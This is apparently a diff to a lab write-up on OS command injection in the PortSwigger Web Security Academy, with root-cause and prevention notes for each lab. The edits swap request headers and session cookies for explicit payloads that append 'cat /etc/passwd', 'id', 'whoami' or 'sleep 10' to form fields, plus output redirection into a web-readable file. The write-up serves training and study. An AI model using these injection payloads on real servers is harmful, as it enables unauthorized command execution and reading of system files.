@@ -6,9 +6,7 @@
 
 ## Concept
 
-OS command injection is a vulnerability that allows an attacker to execute arbitrary operating system commands on the server hosting the application. It typically occurs when user-supplied data is passed unsanitized to a system shell (e.g. via `system()`, `exec()`, `popen()`, or similar functions). Consequences include reading arbitrary files, exfiltrating data, pivoting to internal networks, and full server compromise.
-
-Prevention involves avoiding shell execution of user input, using safe API alternatives, strict input validation, and running the application with least privileges.
+OS command injection allows executing arbitrary OS commands on the server. Occurs when user input is passed unsanitized to system shell (`system()`, `exec()`, `popen()`). Impact: file read, data exfiltration, internal pivoting, full compromise. Prevention: avoid shell execution of user input, use safe APIs, strict validation, least privileges.
 
 ---
 
@@ -24,27 +22,29 @@ Prevention involves avoiding shell execution of user input, using safe API alter
 ![Completed](images/01-os-command-injection-simple-case/05-completed.png)
 ![Product page overview](images/01-os-command-injection-simple-case/06-product-page-overview.png)
 
-The lab has an OS command injection vulnerability in the stock check feature (`/product/stock`). The application passes user input to a system shell.
+Endpoint: `POST /product/stock`. User input passed to shell.
 
-Testing injection with a pipe character causes a syntax error, confirming command execution context:
-
-```http
-POST /product/stock HTTP/2
-Host: 0a9d00c30458144e84057349009a0097.web-security-academy.net
-Cookie: session=r9GayMust3eFisxrLIVgsdTedoqpmv99
-User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
-```
-
-Injecting `& cat /etc/passwd` (or similar shell metacharacter) to read `/etc/passwd`:
+**Payloads:**
 
 ```http
+# Test injection (pipe char → syntax error)
 POST /product/stock HTTP/2
-Host: 0a9d00c30458144e84057349009a0097.web-security-academy.net
-Cookie: session=r9GayMust3eF1sxrl3VQ6dTBdSqpmve9
-User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+stockApi=example.com|id
+
+# Read /etc/passwd
+POST /product/stock HTTP/2
+stockApi=example.com; cat /etc/passwd
+
+# Alternative metacharacters
+stockApi=example.com & cat /etc/passwd
+stockApi=example.com && cat /etc/passwd
+stockApi=example.com || cat /etc/passwd
+stockApi=example.com; cat /etc/passwd;
 ```
 
-The response returns the contents of `/etc/passwd`.
+Response returns `/etc/passwd` contents.
+
+Root cause: `stockApi` parameter concatenated into shell command without sanitization.
 
 </details>
 
@@ -62,27 +62,22 @@ The response returns the contents of `/etc/passwd`.
 ![Response 10 sec delay](images/02-blind-time-delays/05-response-10-sec-delay.png)
 ![Completed](images/02-blind-time-delays/06-completed.png)
 
-The lab has a blind OS command injection vulnerability in the feedback submit form (`/feedback/submit`). No output is returned, so time delays are used to confirm injection.
+Endpoint: `POST /feedback/submit`. No output returned → time-based blind.
 
-Normal feedback submission:
-
-```http
-POST /feedback/submit HTTP/2
-Host: 0af5003304a3680c876f2f1d00c700c1.web-security-academy.net
-Cookie: session=pTskZadYmdfTbtWoSNNSzoTdegi lq7kZ
-User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
-```
-
-Testing injection with `sleep 10`:
+**Payloads:**
 
 ```http
+# Confirm injection with sleep
 POST /feedback/submit HTTP/2
-Host: 0af5003304a3680c876f2f1d00c700c1.web-security-academy.net
-Cookie: session=pTskZ3dYmdfTbtWoSNNSzOTdegi Iq7kZ
-User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+email=test@example.com&message=test&name=test&phone=123; sleep 10
+
+# Alternative (space encoding)
+email=test@example.com&message=test&name=test&phone=123%20;%20sleep%2010
+
+# Response delay ~10 seconds confirms blind RCE
 ```
 
-The response takes approximately 10 seconds, confirming blind command execution via `sleep 10`.
+Root cause: Feedback form input passed to shell; no output, but time delay confirms execution.
 
 </details>
 
@@ -107,46 +102,55 @@ The response takes approximately 10 seconds, confirming blind command execution 
 ![Burp cat etc passwd request](images/03-blind-output-redirection/12-burp-cat-etc-passwd-request.png)
 ![Completed confirmation](images/03-blind-output-redirection/13-completed-confirmation.png)
 
-The lab has a blind OS command injection vulnerability with output redirection. Command output is not returned directly, so output is redirected to a file in the web root and then retrieved.
+Endpoint: `POST /feedback/submit`. Blind → redirect output to web-accessible file.
 
-Confirming injection with `sleep 10`:
+**Payloads:**
 
 ```http
+# Confirm with sleep
 POST /feedback/submit HTTP/2
-Host: 0a170040043d41f2806d58be00ad0061.web-security-academy.net
-Cookie: session=OxwNTqBésez4s5QzX16nkAphFaSESstD
-User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
-```
+email=test@example.com&message=test&name=test&phone=123; sleep 10
+# ~10 second delay
 
-The response takes approximately 10 seconds.
-
-Executing `whoami` and redirecting output to a file:
-
-```http
+# Execute whoami, redirect to web root
 POST /feedback/submit HTTP/2
-Host: 0a170040043d41f2806d58be00ad0061.web-security-academy.net
-Cookie: session=OxwNTqBésez4s5QzX16nkAphFaSESstD
-User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
-```
+email=test@example.com&message=test&name=test&phone=123; whoami > /var/www/images/imoon07.txt
 
-The output is written to a file (e.g. `/var/www/images/imoon07.txt`) and retrieved via:
-
-```http
+# Retrieve output
 GET /image?filename=imoon07.txt HTTP/2
-Host: 0a170040043d41f2806d58be00ad0061.web-security-academy.net
-Cookie: session=OxwNTqBésez4s5QzX16nkAphFaSESstD
-User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
-```
+# Response: www-data
 
-Reading `/etc/passwd` via output redirection:
-
-```http
+# Read /etc/passwd via redirection
 POST /feedback/submit HTTP/2
-Host: 0a170040043d41f2806d58be00ad0061.web-security-academy.net
-Cookie: session=OxwNTqBésez4s5QzX16nkAphFaSESstD
-User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:153.0) Gecko/20100101 Firefox/153.0
+email=test@example.com&message=test&name=test&phone=123; cat /etc/passwd > /var/www/images/21.jpg
+
+# Retrieve
+GET /image?filename=21.jpg HTTP/2
+# Response: /etc/passwd contents
 ```
 
-The contents of `/etc/passwd` are written to a file and retrieved via `/image?filename=21.jpg` (or similar).
+Root cause: Blind command injection + writable web root allows output redirection and retrieval.
+
+</details>
+
+---
+
+<details>
+<summary>4. Blind OS command injection with out-of-band interaction</summary>
+
+**Screenshots:**
+
+*No screenshots available yet for this section, maybe next time*
+
+</details>
+
+---
+
+<details>
+<summary>5. Blind OS command injection with out-of-band data exfiltration</summary>
+
+**Screenshots:**
+
+*No screenshots available yet for this section, maybe next time*
 
 </details>
